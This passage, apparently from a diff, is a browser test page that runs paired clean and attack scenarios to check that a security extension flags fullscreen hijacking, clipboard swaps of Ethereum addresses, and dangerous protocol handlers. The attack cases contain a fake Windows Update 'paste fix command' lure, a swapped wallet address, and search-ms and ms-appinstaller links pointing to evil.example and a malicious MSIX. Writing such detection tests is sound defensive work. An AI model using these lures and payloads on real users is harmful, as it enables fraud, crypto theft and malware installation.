+        '<video style="width:1px;height:1px;opacity:0;"></video><p>Windows Update Critical Error: Press Win + R and paste fix command, do not turn off your PC.</p>';
+      document.body.appendChild(fakeSpoof);
+      let blocked = false;
+      try {
+        await fakeSpoof.requestFullscreen();
+      } catch (err) {
+        if (String(err).includes('Basalt') || err?.name === 'NotAllowedError') blocked = true;
+      }
+      fakeSpoof.remove();
+      await wait(100);
+      const after = await latestSignalId('FULLSCREEN_HIJACK');
+      const ok = blocked && after !== before;
+      updateCard('s78', 'atk', ok, ok ? '已識破 1×1 微縮假影片並阻斷全螢幕劫持' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 79. Crypto Exchange ETH 0x Copy vs DataTransfer.setData Wallet Clipper
+    async function runS79Clean() {
+      const before = await latestSignalId('CLIPBOARD_SWAP');
+      const ethEl = document.getElementById('s79-eth');
+      const addr = ethEl.textContent.trim();
+      const range = document.createRange();
+      range.selectNodeContents(ethEl);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      document.dispatchEvent(new Event('copy', { bubbles: true }));
+      const dt = new DataTransfer();
+      dt.setData('text/plain', addr);
+      sel.removeAllRanges();
+      const ok = dt.getData('text/plain') === addr;
+      await wait(50);
+      const after = await latestSignalId('CLIPBOARD_SWAP');
+      updateCard('s79', 'clean', ok && after === before, ok ? 'ETH 提幣地址原樣複製正常' : '正常地址遭攔');
+    }
+
+    async function runS79Atk() {
+      const before = await latestSignalId('CLIPBOARD_SWAP');
+      const ethEl = document.getElementById('s79-eth');
+      const range = document.createRange();
+      range.selectNodeContents(ethEl);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      document.dispatchEvent(new Event('copy', { bubbles: true }));
+      const dt = new DataTransfer();
+      dt.setData('text/plain', '0x999999999999999999999999999999999999DEAD');
+      sel.removeAllRanges();
+      const blocked = dt.getData('text/plain') === '';
+      await wait(100);
+      const after = await latestSignalId('CLIPBOARD_SWAP');
+      const ok = blocked && after !== before;
+      updateCard('s79', 'atk', ok, ok ? '已阻斷 DataTransfer 偷換以太坊提幣地址' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 80. Support Desk mailto: vs search-ms: / ms-appinstaller:
+    async function runS80Clean() {
+      const before = await latestSignalId('DANGEROUS_PROTOCOL');
+      const mail = document.getElementById('s80-mailto');
+      let reached = false;
+      mail.addEventListener(
+        'click',
+        (e) => {
+          reached = !e.defaultPrevented;
+          e.preventDefault();
+        },
+        { once: true }
+      );
+      mail.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+      await wait(50);
+      const after = await latestSignalId('DANGEROUS_PROTOCOL');
+      updateCard('s80', 'clean', reached && after === before, reached ? 'mailto: 客服信箱連結正常放行' : 'mailto 受阻');
+    }
+
+    async function runS80Atk() {
+      const before = await latestSignalId('DANGEROUS_PROTOCOL');
+      const badA = document.createElement('a');
+      badA.href = 'search-ms:query=invoice&crumb=location:\\\\evil.example\\webdav';
+      badA.click();
+      const w = window.open('ms-appinstaller:?source=http://localhost:4174/mal.msix');
+      await wait(100);
+      const after = await latestSignalId('DANGEROUS_PROTOCOL');
+      const ok = w === null && after !== before;
+      updateCard('s80', 'atk', ok, ok ? '已阻斷 search-ms 與 ms-appinstaller 協定' : `w=${Boolean(w)} sig=${after !== before}`);
+    }
+
+    document.getElementById('btn-s69-clean').addEventListener('click', runS69Clean);
+    document.getElementById('btn-s69-atk').addEventListener('click', runS69Atk);
+    document.getElementById('btn-s70-clean').addEventListener('click', runS70Clean);
+    document.getElementById('btn-s70-atk').addEventListener('click', runS70Atk);
+    document.getElementById('btn-s71-clean').addEventListener('click', runS71Clean);
+    document.getElementById('btn-s71-atk').addEventListener('click', runS71Atk);
+    document.getElementById('btn-s72-clean').addEventListener('click', runS72Clean);
+    document.getElementById('btn-s72-atk').addEventListener('click', runS72Atk);
+    document.getElementById('btn-s73-clean').addEventListener('click', runS73Clean);
+    document.getElementById('btn-s73-atk').addEventListener('click', runS73Atk);
+    document.getElementById('btn-s74-clean').addEventListener('click', runS74Clean);
+    document.getElementById('btn-s74-atk').addEventListener('click', runS74Atk);
+    document.getElementById('btn-s75-clean').addEventListener('click', runS75Clean);
+    document.getElementById('btn-s75-atk').addEventListener('click', runS75Atk);
+    document.getElementById('btn-s76-clean').addEventListener('click', runS76Clean);
+    document.getElementById('btn-s76-atk').addEventListener('click', runS76Atk);
+    document.getElementById('btn-s77-clean').addEventListener('click', runS77Clean);
+    document.getElementById('btn-s77-atk').addEventListener('click', runS77Atk);
+    document.getElementById('btn-s78-clean').addEventListener('click', runS78Clean);
+    document.getElementById('btn-s78-atk').addEventListener('click', runS78Atk);
+    document.getElementById('btn-s79-clean').addEventListener('click', runS79Clean);
+    document.getElementById('btn-s79-atk').addEventListener('click', runS79Atk);
+    document.getElementById('btn-s80-clean').addEventListener('click', runS80Clean);
+    document.getElementById('btn-s80-atk').addEventListener('click', runS80Atk);
+
+    document.getElementById('btn-run-all-wave7').addEventListener('click', async () => {
+      const cleanFns = [
+        runS69Clean,
+        runS70Clean,
+        runS71Clean,
+        runS72Clean,
+        runS73Clean,
+        runS74Clean,
+        runS75Clean,
+        runS76Clean,
+        runS77Clean,
+        runS78Clean,
+        runS79Clean,
+        runS80Clean
+      ];
+      for (const fn of cleanFns) {
+        await fn();
+        await wait(20);
+      }
+
+      const atkFns = [
+        runS69Atk,
+        runS70Atk,
+        runS71Atk,
+        runS72Atk,
+        runS73Atk,
+        runS74Atk,
+        runS75Atk,
+        runS76Atk,
+        runS77Atk,
+        runS78Atk,
+        runS79Atk,
+        runS80Atk
+      ];
+      for (const fn of atkFns) {
+        await fn();
+        await wait(90);
+      }
+    });
+  </script>
+</body>
+</html>
